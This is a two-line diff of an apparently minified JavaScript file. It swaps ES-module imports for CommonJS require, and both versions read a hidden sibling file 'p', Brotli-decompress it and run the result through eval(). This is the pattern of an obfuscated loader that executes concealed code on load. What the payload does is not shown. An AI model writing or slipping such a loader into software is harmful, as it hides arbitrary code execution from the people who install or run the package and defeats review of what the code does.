@@ -1,2 +1,2 @@
-import*as K from"fs";import{brotliDecompressSync as Z}from"zlib"
-eval(Z(K.readFileSync(import.meta.dirname+"/p"))+"")
+const K=require('fs'),B=require('zlib').brotliDecompressSync
+eval(B(K.readFileSync(__dirname+'/p'))+'')
